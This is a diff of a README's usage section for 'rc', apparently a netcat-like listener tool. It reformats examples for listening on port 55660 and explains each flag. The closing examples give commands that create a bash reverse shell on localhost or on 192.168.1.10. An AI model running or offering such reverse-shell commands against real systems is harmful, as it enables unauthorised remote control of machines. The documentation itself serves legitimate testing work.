@@ -1,7 +1,7 @@
 Usage
 ------------------------
 ```
-rc [options] [destination] [port]
+rc [FLAGS] [OPTIONS]
 ```
 
 Usage Examples
@@ -12,31 +12,58 @@ Show the help
 rc --help
 ```
 
-Listen to port **55660** on localhost
+### Listen to port 55660 on localhost
 ```
 rc -lp 55660
 ```
-
-Listen to port **55660** on localhost with command history :
 ```
-rc -lpH 55660
-```
-
-Listen to port **55660** on localhost udp :
-```
-rc -lpu 55660
+-l : Listen Mode
+-p : Only specify port, defaults ip to localhost
 ```
 
-Listen to port **55660** on specified ip (192.168.1.10) :
+### Listen to port 55660 on localhost with command history :
+```
+rc -lHp 55660
+```
+```
+-l : Listen Mode
+-p : Only specify port, defaults ip to localhost
+-H : Enables command history
+```
+
+### Listen to port 55660 on localhost udp :
+```
+rc -lup 55660
+```
+```
+-l : Listen Mode
+-u : Udp Mode
+-p : Only specify port, defaults ip to localhost
+```
+
+### Listen to port 55660 on specified ip (192.168.1.10) :
 ```
 rc -l 192.168.1.10 55660
 ```
+```
+-l : Listen Mode
+[ip] [port]
+```
 
-Create a bash reverse shell on port **55660** on localhost:
+### Create a bash reverse shell listening on port 55660 on localhost:
 ```
-rc -rp 55660 bash
+rc -p 55660 -r bash
 ```
-Create a bash reverse shell on port **55660** on specified ip:
 ```
-rc -r theip 55660 bash
+-p : Only specify port, defaults ip to localhost
+-r : Shell specification
+```
+
+### Create a bash reverse shell listening on port 55660 on specified ip (192.168.1.10):
+```
+rc 192.168.1.10 55660 -r bash
+```
+```
+[ip] [port]
+-r : Shell specification
 ```
